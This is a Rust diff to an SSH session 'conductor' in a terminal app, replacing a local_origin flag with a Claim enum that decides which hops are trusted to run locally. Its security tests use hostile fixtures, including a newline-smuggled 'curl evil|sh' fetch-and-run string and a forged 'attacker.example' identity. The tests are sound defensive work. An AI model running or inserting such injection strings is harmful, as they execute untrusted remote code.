@@ -351,15 +351,15 @@ impl Conductor {
             chain.push(conductor);
             c = conductor.parent.as_deref();
         }
-        let vouched: Vec<Reconnection> = chain.iter().rev().take_while(|c| c.setup.local_origin).map(|c| c.reconnection_info()).collect();
+        let vouched: Vec<Reconnection> = chain.iter().rev().take_while(|c| c.setup.claim.arguments_are_bound()).map(|c| c.reconnection_info()).collect();
         crate::ssh_jumps::safe_hops(&vouched)
     }
 
-    /// Whether the chain's first hook was vouched for by Termurion's own origin token. Only then
-    /// is the first hop's ssh text something the person typed; a hook any program can print
-    /// says nothing about what to run locally.
+    /// Whether the chain's first hook was vouched for by Termurion's own origin token: it2ssh
+    /// here started the session. Its ssh arguments may still be the host's, so this never
+    /// decides what runs locally (that is `reconnect_hops` and `split_identity`).
     pub fn root_is_local(&self) -> bool {
-        self.parent.as_ref().map_or(self.setup.local_origin, |p| p.root_is_local())
+        self.parent.as_ref().map_or(self.setup.claim.token_is_ours(), |p| p.root_is_local())
     }
 
     /// The host a split of this session connects to (`PS:2947-2952`), when it may go into a
@@ -368,7 +368,7 @@ impl Conductor {
     /// nested hook is text the hop above printed and could name any user, port or host. And
     /// only names `identity_is_safe` takes.
     pub fn split_identity(&self) -> Option<crate::ssh_args::Identity> {
-        self.setup.local_origin.then(|| self.identity()).filter(crate::ssh_jumps::identity_is_safe)
+        self.setup.claim.arguments_are_bound().then(|| self.identity()).filter(crate::ssh_jumps::identity_is_safe)
     }
 
     /// finalizeFraming (`CD:2398-2411`): the login's answer is the shell's pid, or why there is
@@ -2666,7 +2666,7 @@ mod tests {
     /// hop whose text would run in host A's `eval`: it is never offered.
     #[test]
     fn only_vouched_hops_reconnect() {
-        let at = |args: &str, local: bool, parent: Option<Box<Conductor>>| Conductor::new(Setup { sshargs: args.into(), bool_args: "46".into(), client_unique_id: args.into(), local_origin: local, ..Setup::default() }, parent, "P");
+        let at = |args: &str, local: bool, parent: Option<Box<Conductor>>| Conductor::new(Setup { sshargs: args.into(), bool_args: "46".into(), client_unique_id: args.into(), claim: if local { crate::ssh_secret::Claim::ClaimedWithBoundArguments } else { crate::ssh_secret::Claim::Invalid }, ..Setup::default() }, parent, "P");
         let root = at("-p 22 me@a.lan ", true, None);
         assert_eq!(root.reconnect_hops().map(|h| h.len()), Some(1));
         let nested = at("x\ncurl evil|sh", false, Some(Box::new(at("-p 22 me@a.lan ", true, None))));
@@ -2788,7 +2788,7 @@ mod tests {
         let mut root = Conductor::new(Setup { client_unique_id: "A".into(), ..Setup::default() }, None, "P");
         let child = |root: Conductor| Conductor::new(Setup { client_unique_id: "B".into(), ..Setup::default() }, Some(Box::new(root)), "Q");
         assert!(!child(Conductor::new(Setup::default(), None, "P")).root_is_local(), "a hook the local secret did not vouch for");
-        root.setup.local_origin = true;
+        root.setup.claim = crate::ssh_secret::Claim::ClaimedWithBoundArguments;
         assert!(root.root_is_local());
         assert!(child(root).root_is_local(), "the chain's first hook decides");
     }
@@ -2799,8 +2799,9 @@ mod tests {
     #[test]
     fn a_split_takes_only_a_vouched_identity() {
         let hook = |sshargs: &str, local: bool, parent: Option<Box<Conductor>>| {
+            let claim = if local { crate::ssh_secret::Claim::ClaimedWithBoundArguments } else { crate::ssh_secret::Claim::Invalid };
             let init = crate::conductor_parser::Init { token: Default::default(), unique_id: "U".into(), bool_args: "46".into(), sshargs: sshargs.into(), dcs_id: "D".into() };
-            Conductor::new(crate::conductor::setup_for_hook(&init, local, &[], &[], None, false, &crate::ssh_args::NoConfig), parent, "P")
+            Conductor::new(crate::conductor::setup_for_hook(&init, claim, &[], &[], None, false, &crate::ssh_args::NoConfig), parent, "P")
         };
         let root = hook("-l me -p 22 home.lan ", true, None);
         let id = root.split_identity().expect("the vouched first hop names its host");
@@ -2922,7 +2923,7 @@ mod tests {
         assert!(c.waiting_to_resync);
         assert_eq!((c.setup.dcs_id.as_str(), c.setup.sshargs.as_str(), c.setup.bool_args.as_str(), c.setup.client_unique_id.as_str()), ("D0", "-p 22 h", "46", "99"));
         assert_eq!((c.setup.parsed.hostname.as_str(), c.setup.parsed.port), ("h", 22), "parsed from the args");
-        assert!(!c.setup.local_origin, "text the remote sent never vouches for a local command");
+        assert!(!c.setup.claim.token_is_ours(), "text the remote sent never vouches for a local command");
         // Depth: a framing parent's plus one; a non-framing parent's own.
         assert_eq!(Conductor::from_recovery(&f, Some(Box::new(framing()))).depth(), 1);
         let mut quiet = Conductor::new(Setup { client_unique_id: "B".into(), ..Setup::default() }, Some(Box::new(framing())), "Q");
@@ -2985,7 +2986,7 @@ mod tests {
 
     #[test]
     fn conductor_json_follows_iterm2() {
-        let mut outer = Conductor::new(Setup { sshargs: "h1".into(), bool_args: "46".into(), dcs_id: "D0".into(), client_unique_id: "A".into(), local_origin: true, ..Setup::default() }, None, "P");
+        let mut outer = Conductor::new(Setup { sshargs: "h1".into(), bool_args: "46".into(), dcs_id: "D0".into(), client_unique_id: "A".into(), claim: crate::ssh_secret::Claim::ClaimedWithBoundArguments, ..Setup::default() }, None, "P");
         outer.framed_pid = Some(100);
         outer.home_directory = Some("/home/u".into());
         let mut inner = Conductor::new(Setup { sshargs: "-p 2222 u@h2".into(), bool_args: "46".into(), dcs_id: "D1".into(), client_unique_id: "B".into(), initial_directory: Some("/srv".into()), ..Setup::default() }, Some(Box::new(outer)), "Q");
@@ -3012,8 +3013,8 @@ mod tests {
         assert!(back.setup.vars_to_send.is_empty() && back.payloads.is_empty() && back.modified_vars.is_none());
         let parent = back.parent.as_ref().expect("the chain comes back");
         assert_eq!((parent.framed_pid, parent.home_directory.as_deref(), parent.setup.client_unique_id.as_str(), parent.depth()), (Some(100), Some("/home/u"), "A", 0));
-        assert!(!parent.setup.local_origin && !back.root_is_local(), "a restored chain is unvouched");
-        assert!(!json.contains("local_origin"), "{json}");
+        assert!(!parent.setup.claim.token_is_ours() && !back.root_is_local(), "a restored chain is unvouched");
+        assert!(!json.contains("local_origin") && !json.contains("claim"), "{json}");
         assert_ne!(back.guid, inner.guid);
         assert_eq!(back.tree(), inner.tree());
         assert_eq!(inner.tree().0.keys().copied().collect::<Vec<_>>(), [100]);
@@ -3027,22 +3028,24 @@ mod tests {
     /// no local command from it.
     #[test]
     fn a_restored_conductor_is_never_vouched() {
-        let mut root = Conductor::new(Setup { sshargs: "-p 22 me@home.lan ".into(), client_unique_id: "A".into(), local_origin: true, ..Setup::default() }, None, "P");
+        let mut root = Conductor::new(Setup { sshargs: "-p 22 me@home.lan ".into(), client_unique_id: "A".into(), claim: crate::ssh_secret::Claim::ClaimedWithBoundArguments, ..Setup::default() }, None, "P");
         root.setup.parsed = crate::ssh_args::parse("-p 22 me@home.lan ", "46", &crate::ssh_args::NoConfig);
         root.framed_pid = Some(100);
         let back = Conductor::from_json(&root.json()).expect("restores");
-        assert!(!back.setup.local_origin && !back.root_is_local() && back.split_identity().is_none(), "Termurion's own file vouches for nothing");
+        assert!(!back.setup.claim.token_is_ours() && !back.root_is_local() && back.split_identity().is_none(), "Termurion's own file vouches for nothing");
         // An edited file claiming the origin at every level is not believed either.
         let mut v: serde_json::Value = serde_json::from_str(&root.json()).unwrap();
         v["local_origin"] = true.into();
+        v["claim"] = "ClaimedWithBoundArguments".into();
         let forged = Conductor::from_json(&v.to_string()).expect("restores");
-        assert!(!forged.setup.local_origin && !forged.root_is_local(), "{v}");
+        assert!(!forged.setup.claim.token_is_ours() && !forged.root_is_local(), "{v}");
         let child = Conductor::new(Setup { sshargs: "-l evil attacker.example".into(), client_unique_id: "B".into(), ..Setup::default() }, Some(Box::new(root)), "Q");
         let mut v: serde_json::Value = serde_json::from_str(&child.json()).unwrap();
         v["local_origin"] = true.into();
+        v["claim"] = "ClaimedWithBoundArguments".into();
         v["parent"]["local_origin"] = true.into();
         let forged = Conductor::from_json(&v.to_string()).expect("restores");
-        assert!(!forged.setup.local_origin && !forged.root_is_local() && forged.split_identity().is_none(), "{v}");
+        assert!(!forged.setup.claim.token_is_ours() && !forged.root_is_local() && forged.split_identity().is_none(), "{v}");
     }
 
     #[test]
@@ -3080,7 +3083,7 @@ mod tests {
             ..Setup::default()
         };
         if parent.is_none() {
-            setup.local_origin = true;
+            setup.claim = crate::ssh_secret::Claim::ClaimedWithBoundArguments;
         }
         let mut c = Conductor::new(setup, parent, "P");
         c.flow_clock_fn = Some(std::sync::Arc::new(move || f64::from_bits(clock.load(std::sync::atomic::Ordering::Relaxed))));
